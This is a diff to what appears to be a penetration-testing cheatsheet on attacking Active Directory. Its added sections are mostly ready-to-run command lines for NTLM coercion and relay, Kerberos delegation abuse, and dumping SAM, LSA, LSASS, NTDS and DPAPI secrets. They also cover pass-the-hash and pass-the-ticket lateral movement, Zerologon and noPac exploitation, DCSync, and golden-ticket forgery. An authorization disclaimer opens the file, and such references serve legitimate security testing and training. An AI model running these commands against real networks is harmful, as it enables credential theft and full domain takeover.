@@ -6,7 +6,9 @@ category_label: "Cheatsheet"
 
 A condensed reference for the Active Directory primitives that show up again and
 again. Commands assume NetExec (`nxc`), Impacket, Certipy, and bloodyAD. Techniques
-only: run them only against systems you're authorized to test.
+only: run them only against systems you're authorized to test. For the lifecycle view
+of how these fit together, see the
+[AD Attack Map]({{ '/notes/ad-attack-map/' | relative_url }}).
 
 ## Kerberos roasting
 
@@ -51,6 +53,7 @@ certipy-ad auth -pfx administrator.pfx -dc-ip <dc>
 
 - Use `-ldap-port 389` when RPC times out (dynamic high ports blocked).
 - Add `-sid` to beat the "Object SID mismatch" from modern DC patches.
+- For ESC2 through ESC10 and the relay-based ESC8, see the ADCS lane in the [AD Attack Map]({{ '/notes/ad-attack-map/' | relative_url }}).
 
 ## gMSA
 
@@ -66,6 +69,83 @@ impacket-secretsdump -sam sam.save -system system.save LOCAL
 ```
 
 Works even when `whoami /priv` shows the privilege as *Disabled*.
+
+## NTLM relay & coercion
+
+Coerce a machine account to authenticate, then relay it somewhere useful.
+
+```bash
+# coerce (pick one)
+PetitPotam.py -d <dom> -u <u> -p <p> <listener> <target>
+printerbug.py '<dom>/<u>:<p>'@<target> <listener>
+coercer.py -u <u> -d <dom> -p <p> -t <target> -l <listener>
+
+# relay targets
+nxc smb <range> --gen-relay-list relay.txt                  # find unsigned SMB first
+ntlmrelayx.py -tf relay.txt -smb2support -socks             # SMB (unsigned hosts)
+ntlmrelayx.py -t ldaps://<dc> --remove-mic --delegate-access --add-computer   # RBCD
+ntlmrelayx.py -t ldap://<dc> --shadow-credentials --shadow-target '<dc>'      # shadow creds
+ntlmrelayx.py -t http://<dc>/certsrv/certfnsh.asp --adcs --template DomainController  # ESC8
+ntlmrelayx.py -t dcsync://<dc2> -smb2support                # relay DC auth straight to DCSync
+```
+
+## Kerberos delegation
+
+```bash
+# unconstrained: coerce a DC, grab its TGT from memory
+Rubeus.exe monitor /interval:5            # or: sekurlsa::tickets /export
+
+# constrained (msDS-AllowedToDelegateTo): S4U
+getST.py -spn <spn> -impersonate administrator -hashes :<hash> '<dom>/<svc_account>'
+
+# RBCD: add a computer I control, set it as the delegate, then S4U
+addcomputer.py -computer-name 'EVIL$' -computer-pass '<p>' '<dom>/<u>:<p>'
+rbcd.py -delegate-from 'EVIL$' -delegate-to '<target>$' -action write -hashes :<hash> '<dom>/<u>'
+getST.py -self -impersonate administrator -dc-ip <dc> '<dom>/EVIL$:<p>'
+```
+
+## Credential dumping (local admin on a host)
+
+```bash
+nxc smb <ip> -u <u> -p <p> --sam        # local SAM hashes
+nxc smb <ip> -u <u> -p <p> --lsa        # LSA secrets (service / machine creds)
+nxc smb <ip> -u <u> -p <p> -M lsassy    # LSASS: plaintext, NT hashes, TGTs
+nxc smb <dc> -u <u> -p <p> --ntds       # full NTDS.dit on a DC
+DonPAPI <dom>/<u>:<p>@<ip>              # DPAPI: browser & credential-vault secrets
+```
+
+Offline from saved hives: `secretsdump.py -sam SAM -system SYSTEM LOCAL`.
+
+## Lateral movement by secret
+
+| I hold | One-liner |
+|---|---|
+| password | `psexec.py <dom>/<u>:<p>@<ip>` or `evil-winrm -i <ip> -u <u> -p <p>` |
+| NT hash (PTH) | `wmiexec.py -hashes :<hash> <u>@<ip>` or `evil-winrm -i <ip> -u <u> -H <hash>` |
+| NT hash / AES (PTK) | `getTGT.py -hashes :<hash> <dom>/<u>`, then Impacket with `-k -no-pass` |
+| ticket (PTT) | `export KRB5CCNAME=t.ccache; psexec.py -k -no-pass <dom>/<u>@<fqdn>` |
+| cert (PTCert) | `certipy auth -pfx <c>.pfx -dc-ip <dc>` for an NT hash / TGT |
+
+## Quick-win CVEs
+
+```bash
+nxc smb <dc> -M zerologon             # CVE-2020-1472 (exploit via the safe relay path)
+nxc smb <dc> -u <u> -p <p> -M nopac   # CVE-2021-42278/42287 -> DCSync
+findstr /S /I cpassword \\<fqdn>\sysvol\*.xml   # GPP MS14-025
+# also: PrintNightmare (CVE-2021-1675/34527), Certifried (CVE-2022-26923, certipy account create)
+```
+
+## DCSync & persistence
+
+```bash
+secretsdump.py '<dom>/<u>:<p>'@<dc>                 # DCSync everything
+mimikatz "lsadump::dcsync /user:<dom>\krbtgt"      # just krbtgt
+ticketer.py -aesKey <krbtgt_aes> -domain-sid <sid> -domain <dom> anyuser   # golden ticket
+```
+
+See the [DCSync]({{ '/notes/dcsync/' | relative_url }}),
+[Golden Ticket]({{ '/notes/golden-ticket/' | relative_url }}) and
+[Silver Ticket]({{ '/notes/silver-ticket/' | relative_url }}) notes for the full workflow.
 
 ## Pivoting (Chisel)
 
